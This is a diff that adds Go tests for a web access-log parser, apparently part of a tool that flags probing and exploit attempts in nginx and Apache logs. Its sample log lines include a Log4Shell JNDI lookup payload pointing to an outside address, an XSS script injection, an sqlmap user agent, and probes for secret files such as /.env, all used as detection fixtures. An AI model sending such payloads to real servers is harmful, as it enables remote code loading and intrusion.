@@ -1,0 +1,95 @@
+package sources
+
+import (
+	"context"
+	"fmt"
+	"io"
+	"log/slog"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/moyaicloud/sneechbot/internal/config"
+	"github.com/moyaicloud/sneechbot/internal/event"
+)
+
+const ts = `[05/Dec/2026:10:00:00 +0000]`
+
+func TestParseAccessLine(t *testing.T) {
+	cfg := config.Default().Sources.Webserver
+	for _, tc := range []struct {
+		name, line, kind, key string
+	}{
+		{"nginx probe refused", `198.51.100.7 - - ` + ts + ` "GET /.env HTTP/1.1" 404 153 "-" "Mozilla/5.0 (l9scan/2.0)"`, event.KindProbe, "/.env"},
+		{"apache common probe", `198.51.100.7 - - ` + ts + ` "GET /.git/config HTTP/1.0" 403 199`, event.KindProbe, "/.git/config"},
+		{"exploit, even if served", `198.51.100.8 - - ` + ts + ` "GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1" 200 612 "-" "curl/8.0"`, event.KindExploit, ""},
+		{"attack tool", `198.51.100.9 - - ` + ts + ` "GET / HTTP/1.1" 200 612 "-" "sqlmap/1.7.2#stable"`, event.KindExploit, ""},
+		{"IPv6 client", `2001:db8::7 - - ` + ts + ` "GET /phpmyadmin/ HTTP/1.1" 404 153 "-" "Mozilla/5.0"`, event.KindProbe, "/phpmyadmin/"},
+		{"served sensitive path", `198.51.100.7 - - ` + ts + ` "GET /wp-login.php HTTP/1.1" 200 4096 "-" "Mozilla/5.0"`, "", ""},
+		{"ordinary 404", `198.51.100.7 - - ` + ts + ` "GET /images/missing.png HTTP/1.1" 404 153 "https://example.com/" "Mozilla/5.0"`, "", ""},
+		{"ordinary page", `198.51.100.7 - alice ` + ts + ` "GET /blog/ HTTP/2.0" 200 9000 "-" "Mozilla/5.0"`, "", ""},
+		{"apache escaped quote", `198.51.100.7 - - ` + ts + ` "GET /search?q=\"x\" HTTP/1.1" 200 10 "-" "Mozilla/5.0"`, "", ""},
+		{"nginx escaped quote, exploit", `198.51.100.7 - - ` + ts + ` "GET /?a=\x22<script>alert(1)</script> HTTP/1.1" 200 10 "-" "Mozilla/5.0"`, event.KindExploit, ""},
+		{"TLS junk on port 80", `198.51.100.7 - - ` + ts + ` "\x16\x03\x01\x02\x00\x01\x00\x01\xFC\x03\x03" 400 157 "-" "-"`, "", ""},
+		{"empty request", `198.51.100.7 - - ` + ts + ` "-" 400 0 "-" "-"`, "", ""},
+		{"not an access log", `Dec  5 10:00:00 web1 nginx[1]: worker process started`, "", ""},
+	} {
+		p, ok := ParseAccessLine(tc.line, &cfg)
+		if (tc.kind != "") != ok || (ok && (p.Event.Kind != tc.kind || p.Event.Key != tc.key)) {
+			t.Errorf("%s: ok=%v event=%+v, want kind %q key %q", tc.name, ok, p.Event, tc.kind, tc.key)
+		}
+		if ok && (p.Event.Source != event.SourceWeb || p.Event.Rule != event.RuleWeb || len(p.Event.Categories) == 0) {
+			t.Errorf("%s: event = %+v", tc.name, p.Event)
+		}
+	}
+
+	p, _ := ParseAccessLine(`198.51.100.7 - - `+ts+` "GET /.env HTTP/1.1" 404 153 "-" "Mozilla/5.0"`, &cfg)
+	if p.Event.Detail != `GET /.env HTTP/1.1\nUser-Agent: Mozilla/5.0` || fmt.Sprint(p.Event.Categories) != "[19 21]" || p.Cloudflare {
+		t.Errorf("probe event = %+v", p)
+	}
+	if p, ok := ParseAccessLine(`104.16.1.1 - - `+ts+` "GET /.env HTTP/1.1" 404 153 "-" "Mozilla/5.0"`, &cfg); !ok || !p.Cloudflare {
+		t.Errorf("Cloudflare address not flagged: %+v", p)
+	}
+	cfg.IgnorePaths = []string{"/wp-login.php"}
+	if _, ok := ParseAccessLine(`198.51.100.7 - - `+ts+` "GET /wp-login.php HTTP/1.1" 404 153 "-" "x"`, &cfg); ok {
+		t.Error("ignore_paths not applied")
+	}
+}
+
+func TestWebSourceFollowsGlobAndSkipsCloudflare(t *testing.T) {
+	dir := t.TempDir()
+	lines := map[string][]string{
+		"site-a.access.log": {`198.51.100.7 - - ` + ts + ` "GET /.env HTTP/1.1" 404 153 "-" "x"`},
+		"site-b.access.log": {
+			`198.51.100.8 - - ` + ts + ` "GET /boaform/admin/formLogin HTTP/1.1" 404 153 "-" "x"`,
+			`104.16.1.1 - - ` + ts + ` "GET /.env HTTP/1.1" 404 153 "-" "x"`,
+		},
+	}
+	for name, ls := range lines {
+		if err := os.WriteFile(filepath.Join(dir, name), []byte(strings.Join(ls, "\n")+"\n"), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	cfg := config.Default().Sources.Webserver
+	cfg.Enabled, cfg.FromStart, cfg.Paths = true, true, []string{filepath.Join(dir, "*.access.log")}
+	out := make(chan event.Event, 8)
+	h := event.NewHealth()
+	w := &Web{Cfg: &cfg, Out: out, Health: h, Offsets: &memOffsets{}, Now: time.Now,
+		Logger: slog.New(slog.NewTextHandler(io.Discard, nil))}
+	ctx, cancel := context.WithCancel(context.Background())
+	done := make(chan struct{})
+	go func() { _ = w.Run(ctx); close(done) }()
+	defer func() { cancel(); <-done }()
+	got := collect(out, 3, 3*time.Second)
+	if len(got) != 2 {
+		t.Fatalf("events = %+v", got)
+	}
+	time.Sleep(100 * time.Millisecond)
+	for _, st := range h.Snapshot() {
+		if st.Name == event.SourceWeb && (st.OK || !strings.Contains(st.Message, "Cloudflare")) {
+			t.Fatalf("health should explain the Cloudflare addresses: %+v", st)
+		}
+	}
+}
